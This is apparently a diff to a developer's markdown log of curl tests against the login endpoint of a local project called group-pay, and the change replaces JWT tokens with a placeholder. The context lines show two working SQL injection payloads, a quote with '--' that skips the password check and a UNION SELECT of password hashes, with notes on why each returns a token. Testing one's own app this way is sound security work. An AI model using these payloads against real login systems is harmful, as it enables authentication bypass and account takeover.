@@ -32,7 +32,7 @@ mori@pc-moritz:~/git/group-pay> curl -X POST "$BASE/register?email=alice%40x.com
 {"email":"alice@x.com"}
 
 mori@pc-moritz:~/git/group-pay> curl -X POST "$BASE/login?email=alice%40x.com&password=secret123" 
-{"token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjF9.poptiU4cVJayalWC_n2zGrb1_6Rnzd48TbWLbpsu7lM"}
+{"token":"<token>"}
 
 mori@pc-moritz:~/git/group-pay> curl -X POST "$BASE/login?email=alice%40x.com&password=wrongpass" 
 {"detail":"bad password"}
@@ -46,7 +46,7 @@ mori@pc-moritz:~/git/group-pay> curl -X POST "$BASE/login?email=nobody%40x.com&p
 
 ```bash
 mori@pc-moritz:~/git/group-pay> curl -X POST "$BASE/login?email=alice%40x.com'--&password=anything"
-{"token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjF9.poptiU4cVJayalWC_n2zGrb1_6Rnzd48TbWLbpsu7lM"}
+{"token":"<token>"}
 ```
 
 **Result:** 200, and the token without putting in the password. This is the result of the password check being commented out by the '--' in the sql statement
@@ -55,7 +55,7 @@ mori@pc-moritz:~/git/group-pay> curl -X POST "$BASE/login?email=alice%40x.com'--
 
 ```bash
 mori@pc-moritz:~/git/group-pay> curl -X POST "$BASE/login?email=x'%20UNION%20SELECT%20id,password_hash%20FROM%20users--&password=x"
-{"token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjF9.poptiU4cVJayalWC_n2zGrb1_6Rnzd48TbWLbpsu7lM"}
+{"token":"<token>"}
 ```
 
 **Result:** 200, and the token of the only entry in users. The password check also is skippd and the email variable is used to inject a union
@@ -63,5 +63,5 @@ mori@pc-moritz:~/git/group-pay> curl -X POST "$BASE/login?email=x'%20UNION%20SEL
 ## Token returned by all three (identical)
 
 ```
-eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjF9.poptiU4cVJayalWC_n2zGrb1_6Rnzd48TbWLbpsu7lM"
+<token>
 ```
